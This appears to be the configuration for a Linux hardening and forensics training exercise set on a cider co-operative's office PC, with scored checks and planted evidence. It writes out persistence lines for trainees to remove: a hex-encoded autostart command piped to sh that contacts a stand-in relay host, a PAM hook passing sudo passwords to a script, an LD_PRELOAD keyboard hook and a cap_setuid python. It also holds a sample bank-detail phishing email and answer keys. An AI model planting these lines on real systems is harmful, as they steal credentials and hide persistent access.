@@ -1,0 +1,244 @@
+# Hard · Linux Mint 21.3 (Cinnamon) office desktop of a cider co-operative.
+# The office label printer is shared with the other PCs through CUPS, and SSH
+# is used for remote support. Most of what the intruder left starts with the
+# graphical session or the network, not from cron or systemd.
+bluefire: 1
+id: mint21-orchard-hard
+name: Ashgrove Cider Co-operative Office Desk
+target: {os: mint, versions: ["21.3"]}
+difficulty: hard
+seed: 58031
+
+story:
+  company: Ashgrove Cider Co-operative
+  text: |
+    Ashgrove Cider Co-operative presses apples for forty orchards and sells
+    the cider under one label. This Linux Mint 21.3 PC sits in the
+    co-operative's office: staff answer member emails in Thunderbird, keep the
+    member lists in LibreOffice, and print bottle labels on the label printer
+    attached to it. The printer is shared with the other office PCs through
+    CUPS: printer sharing must stay on and the firewall must keep letting the
+    other PCs print. The volunteer who looks after the office computers
+    connects with SSH for remote support; SSH must keep working.
+
+    The account scanner is used by the office copier to save scanned
+    delivery notes and must be kept. A new member services assistant,
+    Teodora, starts on Monday: create an account for her (teodora), as a
+    standard user.
+
+    Last month several members received an email from the co-operative's
+    address asking them to update their bank details for the harvest
+    payment. Nobody in the office sent it. Find out what happened, answer the
+    questions on the desktop and secure the PC without breaking printing or
+    remote support.
+
+you: {name: nell}
+users:
+  admins:
+    - {name: orla, password: "Pomace#Russet48"}
+    - {name: tamsin, password: "Bramley!Cask73"}
+  standard: [rosheen, gwilym, cathal, morwenna, piran, scanner]
+services:
+  critical: [cups, ssh]
+software:
+  required: [thunderbird, libreoffice-calc]
+firewall: ufw
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8}
+
+vars:
+  intruder: {username: true}
+  uphost: {pick_from: [send.filedrop-cloud.net, share.boxtransfer.io, upload.fastsend-files.org]}
+  c2host: {pick_from: [cdn.cinnamon-themes.net, update.mintapplets.org, sync.desktop-widgets.io]}
+  acct: {pick_from: ["40-17-62 31884520", "20-44-91 70316658", "60-83-05 12457993"]}
+  pkgname: {pick_from: [rinetd, stunnel4, socat]}
+  usbfile: {pick_from: [members-bank-details.ods, harvest-payments-2026.ods, orchard-contacts.ods]}
+
+groups:
+  - {id: pw, title: Password policy, points: 9, mode: proportional}
+  - {id: fw, title: Firewall, points: 6, mode: all_or_nothing}
+
+checks:
+  # Forensics
+  - id: fq-upload
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "rosheen's old Google Chrome profile ('Profile 2', no longer used) still has its history. To which file-sharing site was the members list uploaded? ( EXAMPLE: example.com )"
+      answers: ["${uphost}"]
+      store: sqlite
+      path: "~rosheen/.config/google-chrome/Profile 2/History"
+      content: |
+        https://mail.ashgrove-cider.example/ | Inbox - Ashgrove | 2026-03-04T08:41:22Z
+        https://${uphost}/ | Send large files free | 2026-03-04T18:22:07Z
+        https://${uphost}/upload/complete?id=7Hq2 | Upload complete: members-2026.ods | 2026-03-04T18:24:51Z
+        https://www.bbc.co.uk/weather | Weather | 2026-03-05T07:58:10Z
+  - id: fq-autostart
+    type: forensics.question
+    points: 6
+    params:
+      question: "A program that starts with every desktop session decodes a hidden command before running it. Which host name does that command contact?"
+      answers: ["${c2host}"]
+  - id: fq-mail
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "An email in rosheen's Thunderbird 'Sent' folder carried a small text attachment. Which bank account (sort code and number) does the attachment give? ( EXAMPLE: 11-22-33 12345678 )"
+      answers: ["${acct}"]
+      store: file
+      path: "~rosheen/.thunderbird/x8k2m1pd.default-release/Mail/Local Folders/Sent"
+      content: |
+        From - Wed Mar 04 18:31:02 2026
+        From: Ashgrove Cider Co-operative <office@ashgrove-cider.example>
+        To: members-list@ashgrove-cider.example
+        Subject: Harvest payment: please confirm your bank details
+        Date: Wed, 4 Mar 2026 18:31:02 +0000
+        MIME-Version: 1.0
+        Content-Type: multipart/mixed; boundary="----=_Part_1840"
+
+        ------=_Part_1840
+        Content-Type: text/plain; charset=UTF-8
+
+        Dear member, this year's harvest payment goes to the new account in the attached note.
+
+        ------=_Part_1840
+        Content-Type: text/plain; name="new-account.txt"
+        Content-Disposition: attachment; filename="new-account.txt"
+        Content-Transfer-Encoding: base64
+
+        {{b64:Ashgrove Cider Co-operative harvest account: ${acct} (Monzo)}}
+        ------=_Part_1840--
+  - id: fq-apt
+    type: forensics.evidence
+    points: 5
+    params:
+      question: "APT's older, compressed history log shows a package installed by an account that is not on the staff list. Which package?"
+      answers: ["${pkgname}"]
+      store: gzip
+      path: /var/log/apt/history.log.1.gz
+      content: |
+        Start-Date: 2026-03-02  10:02:11
+        Commandline: apt-get -y install libreoffice-calc
+        Requested-By: orla (1001)
+        Upgrade: libreoffice-calc:amd64 (1:7.3.7-0ubuntu0.22.04.9, 1:7.3.7-0ubuntu0.22.04.10)
+        End-Date: 2026-03-02  10:03:40
+
+        Start-Date: 2026-03-04  18:05:33
+        Commandline: apt install ${pkgname}
+        Requested-By: ${intruder} (1009)
+        Install: ${pkgname}:amd64 (1:5.3.5-1)
+        End-Date: 2026-03-04  18:05:39
+  - id: fq-usb
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "gwilym's desktop keeps a list of recently opened files. Which spreadsheet did gwilym open from a USB stick? ( EXAMPLE: report.ods )"
+      answers: ["${usbfile}"]
+      store: file
+      path: "~gwilym/.local/share/recently-used.xbel"
+      content: |
+        <?xml version="1.0" encoding="UTF-8"?>
+        <xbel version="1.0" xmlns:bookmark="http://www.freedesktop.org/standards/desktop-bookmarks" xmlns:mime="http://www.freedesktop.org/standards/shared-mime-info">
+          <bookmark href="file:///home/gwilym/Documents/label-run-march.odt" added="2026-03-02T09:14:02Z" modified="2026-03-02T09:14:02Z" visited="2026-03-02T09:14:02Z"/>
+          <bookmark href="file:///media/gwilym/KINGSTON/${usbfile}" added="2026-03-04T17:51:40Z" modified="2026-03-04T17:51:40Z" visited="2026-03-04T17:51:40Z"/>
+          <bookmark href="file:///home/gwilym/Documents/orchard-visits.ods" added="2026-03-05T11:20:13Z" modified="2026-03-05T11:20:13Z" visited="2026-03-05T11:20:13Z"/>
+        </xbel>
+
+  # Accounts
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}}
+  - {id: piran-admin, type: admin.unauthorized, points: 4, params: {user: piran}}
+  - {id: cathal-weak, type: user.weak_password, points: 3, params: {user: cathal, password: "cider2024"}}
+  - {id: morwenna-empty, type: user.empty_password, points: 4, params: {user: morwenna}}
+  - {id: new-teodora, type: task.user_create, points: 3, params: {user: teodora}}
+
+  # Policy
+  - {id: pw-minlen, type: policy.pam_pwquality, group: pw, params: {key: minlen, expect: ">=12", plant: "6"}}
+  - {id: pw-maxdays, type: policy.login_defs, group: pw, params: {key: PASS_MAX_DAYS, expect: "<=90", plant: "99999"}}
+  - {id: pw-lockout, type: policy.pam_faillock, group: pw, params: {key: deny, expect: "<=5"}}
+
+  # Requirements
+  - {id: cups-share-keep, type: config.keep, points: -6, params: {path: /etc/cups/cupsd.conf, format: space, key: Browsing, expect: "~^(?i:yes|on)$", value: "Yes", prose: "The label printer is shared with the other office PCs, so CUPS printer sharing (Browsing) must stay on."}}
+  - {id: keep-schedule, type: file.required, points: -6, params: {path: "~rosheen/Documents/press-schedule-2026.ods", kind: document}}
+
+  # Persistence in the desktop session and the network
+  - id: xdg-autostart
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/xdg/autostart/cinnamon-clipboard-sync.desktop
+      header: "[Desktop Entry]\nType=Application\nName=Cinnamon Clipboard Sync\nNoDisplay=true\nX-GNOME-Autostart-enabled=true\n"
+      line: "Exec=sh -c \"echo {{hex:/usr/local/bin/cinnamon-clip-sync --relay ${c2host}}} | xxd -r -p | sh\""
+      needle: "| xxd -r -p | sh"
+      scan: ["/etc/xdg/autostart/*"]
+      script: /usr/local/bin/cinnamon-clip-sync
+      title: "Every desktop session no longer starts a hex-encoded command"
+  - id: nm-dispatcher
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/NetworkManager/dispatcher.d/70-ashgrove-vpn
+      header: "#!/bin/sh\n"
+      line: "/usr/local/sbin/ash-tunnel \"$1\" \"$2\" >/dev/null 2>&1 &"
+      needle: "ash-tunnel"
+      mode: "755"
+      script: /usr/local/sbin/ash-tunnel
+      title: "NetworkManager no longer runs an unknown program as root whenever a connection comes up"
+  - id: lightdm-setup
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/lightdm/lightdm.conf.d/60-ashgrove-display.conf
+      header: "[Seat:*]\n"
+      line: "display-setup-script=/usr/local/sbin/ash-display"
+      needle: "/usr/local/sbin/ash-display"
+      scan: [/etc/lightdm/lightdm.conf, "/etc/lightdm/lightdm.conf.d/*", "/usr/share/lightdm/lightdm.conf.d/*"]
+      script: /usr/local/sbin/ash-display
+      title: "The login screen no longer runs an unknown program as root"
+  - id: xsession
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/X11/Xsession.d/55ashgrove-env
+      line: "export LD_PRELOAD=/usr/local/lib/ashgrove/libkbhook.so"
+      needle: "libkbhook.so"
+      scan: ["/etc/X11/Xsession.d/*", /etc/environment]
+      title: "Graphical sessions no longer load an unknown library into every program"
+  - id: skel-bashrc
+    type: backdoor.line
+    points: 5
+    params:
+      path: /etc/skel/.bashrc
+      line: "(/usr/local/bin/.ash-sync >/dev/null 2>&1 &)"
+      needle: ".ash-sync"
+      script: /usr/local/bin/.ash-sync
+      title: "New accounts no longer get a .bashrc that starts an unknown program"
+      fix: "/etc/skel/.bashrc is copied into every new home directory; remove the line from it, and from the .bashrc of any account created since (teodora's, if you created it first)."
+  - id: pam-sudo
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/pam.d/sudo
+      line: "auth\toptional\tpam_exec.so quiet expose_authtok /usr/local/sbin/ash-pwlog"
+      needle: "ash-pwlog"
+      before: "@include common-auth"
+      script: /usr/local/sbin/ash-pwlog
+      title: "sudo no longer hands every password typed to it to an unknown program"
+  - {id: sudo-less, type: sudoers.rule, points: 5, params: {kind: nopasswd, who: "%plugdev", file: 40-label-printer}}
+  - {id: cap-python, type: file.capability, points: 7, params: {path: /usr/bin/python3.10, cap: "cap_setuid+ep", title: "python3.10 no longer carries the cap_setuid capability (any user could become root)"}}
+  - {id: suid-taskset, type: suid.unauthorized, points: 5, params: {path: /usr/bin/taskset}}
+
+  # Services and desktop
+  - {id: ssh-empty, type: ssh.setting, points: 6, params: {key: PermitEmptyPasswords, expect: "no", plant: "yes", file: /etc/ssh/sshd_config.d/20-remote-support.conf}}
+  - {id: lock-screen, type: desktop.dconf, points: 3, params: {key: /org/cinnamon/desktop/screensaver/lock-enabled, expect: "true", plant: "false", default: "true", title: "The screen locks again when the screensaver starts"}}
+  - {id: k-kptr, type: sysctl.setting, points: 4, params: {key: kernel.kptr_restrict, expect: ">=1", plant: "0"}}
+  - {id: k-symlinks, type: sysctl.setting, points: 4, params: {key: fs.protected_symlinks, expect: "1", plant: "0"}}
+
+  # Firewall and software
+  - {id: fw-on, type: firewall.ufw_enabled, group: fw}
+  - {id: fw-default, type: firewall.ufw_default, group: fw}
+  - {id: fw-ipp, type: firewall.ufw_required_rule, points: -6, params: {port: 631}}
+  - {id: fw-ssh, type: firewall.ufw_required_rule, points: -6, params: {port: 22}}
+  - {id: fw-vnc, type: firewall.ufw_extra_rule, points: 4, params: {port: 5900}}
+  - {id: rm-x11vnc, type: package.prohibited, points: 3, params: {package: x11vnc}}
+  - {id: rm-aircrack, type: package.prohibited, points: 3, params: {package: aircrack-ng}}
+  - {id: rm-music, type: file.prohibited, points: 3, params: {path: "~piran/Music/wassail-night-mix.mp3", kind: media}}
